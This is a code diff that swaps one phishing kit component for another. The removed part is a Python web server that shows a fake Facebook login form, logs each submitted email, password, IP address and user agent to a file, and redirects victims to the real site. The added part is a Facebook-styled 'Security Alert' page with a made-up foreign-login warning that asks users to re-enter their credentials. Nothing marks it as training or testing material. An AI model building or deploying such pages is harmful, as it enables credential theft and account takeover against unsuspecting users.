@@ -1,85 +1,96 @@
-import http.server
-import socketserver
-import json
-from urllib.parse import urlparse, parse_qs
-import datetime
-import os
-
-PORT = 8080
-LOG_FILE = "creds.json"
-
-class Handler(http.server.SimpleHTTPRequestHandler):
-    def do_GET(self):
-        parsed_path = urlparse(self.path)
-        if parsed_path.path == '/':
-            self.send_response(200)
-            self.send_header('Content-type', 'text/html')
-            self.end_headers()
-            
-            # Facebook Login Page HTML
-            html = """
-            <!DOCTYPE html>
-            <html>
-            <head>
-                <title>Log in to Facebook</title>
-                <meta name="viewport" content="width=device-width, initial-scale=1">
-                <style>
-                    body { background-color: #f0f2f5; font-family: Helvetica, Arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
-                    .container { background: white; padding: 20px; border-radius: 8px; box-shadow: 0 2px 4px rgba(0,0,0,.1); width: 350px; text-align: center; }
-                    h2 { color: #1877f2; margin-bottom: 20px; }
-                    input { width: 90%; padding: 12px; margin: 10px 0; border: 1px solid #ddd; border-radius: 6px; font-size: 16px; }
-                    button { width: 90%; padding: 12px; background-color: #1877f2; color: white; border: none; border-radius: 6px; font-weight: bold; font-size: 16px; cursor: pointer; }
-                    button:hover { background-color: #166fe5; }
-                    .forgot { display: block; margin-top: 15px; color: #1877f2; text-decoration: none; font-size: 14px; }
-                </style>
-            </head>
-            <body>
-                <div class="container">
-                    <h2>Facebook</h2>
-                    <form id="loginForm" action="/" method="POST">
-                        <input type="email" name="email" placeholder="Email or Phone Number" required>
-                        <input type="password" name="pass" placeholder="Password" required>
-                        <button type="submit">Log In</button>
-                    </form>
-                    <a href="#" class="forgot">Forgot password?</a>
-                </div>
-            </body>
-            </html>
-            """
-            self.wfile.write(html.encode())
-            
-    def do_POST(self):
-        content_length = int(self.headers['Content-Length'])
-        post_data = self.rfile.read(content_length)
-        params = parse_qs(post_data.decode())
-        
-        email = params.get('email', [''])[0]
-        password = params.get('pass', [''])[0]
-        ip = self.client_address[0]
-        user_agent = self.headers.get('User-Agent', 'Unknown')
-        timestamp = datetime.datetime.now().isoformat()
-        
-        log_entry = {
-            "timestamp": timestamp,
-            "ip": ip,
-            "user_agent": user_agent,
-            "email": email,
-            "password": password
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebook - Security Alert</title>
+    <style>
+        body {
+            font-family: Helvetica, Arial, sans-serif;
+            background-color: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
         }
-        
-        with open(LOG_FILE, 'a') as f:
-            f.write(json.dumps(log_entry) + "\n")
-            
-        print(f"[+] Captured: {email} / {password}")
-        
-        self.send_response(302)
-        self.send_header('Location', 'https://www.facebook.com/')
-        self.end_headers()
-        self.wfile.write(b"Redirecting...")
+        .container {
+            background: white;
+            padding: 40px;
+            border-radius: 8px;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+            text-align: center;
+            width: 350px;
+        }
+        .logo {
+            color: #1877f2;
+            font-size: 40px;
+            font-weight: bold;
+            margin-bottom: 20px;
+        }
+        h2 {
+            color: #1c1e21;
+            font-size: 20px;
+            margin-bottom: 10px;
+        }
+        p {
+            color: #606770;
+            font-size: 14px;
+            margin-bottom: 20px;
+        }
+        input {
+            width: 90%;
+            padding: 12px;
+            margin: 5px 0;
+            border: 1px solid #dddfe2;
+            border-radius: 6px;
+            font-size: 16px;
+        }
+        button {
+            width: 95%;
+            padding: 12px;
+            background-color: #1877f2;
+            color: white;
+            border: none;
+            border-radius: 6px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        button:hover {
+            background-color: #166fe5;
+        }
+        .alert-box {
+            background-color: #fff8e6;
+            border: 1px solid #ffe58f;
+            padding: 10px;
+            border-radius: 5px;
+            margin-bottom: 20px;
+            color: #8a6d3b;
+            font-size: 13px;
+        }
+    </style>
+</head>
+<body>
 
-    def log_message(self, format, *args):
-        pass
+<div class="container">
+    <!-- The Logo -->
+    <div class="logo">facebook</div>
+    
+    <h2>Security Alert</h2>
+    <p>We noticed a new login to your account from <strong>Netherlands</strong>.</p>
+    
+    <div class="alert-box">
+        ⚠️ Please verify your identity to keep your account secure.
+    </div>
 
-with socketserver.TCPServer(("", PORT), Handler) as httpd:
-    print(f"Serving on port {PORT}")
-    httpd.serve_forever()
+    <form action="#" method="POST">
+        <input type="text" name="email" placeholder="Email or Phone Number" required>
+        <input type="password" name="pass" placeholder="Password" required>
+        <button type="submit">Log In</button>
+    </form>
+</div>
+
+</body>
+</html>
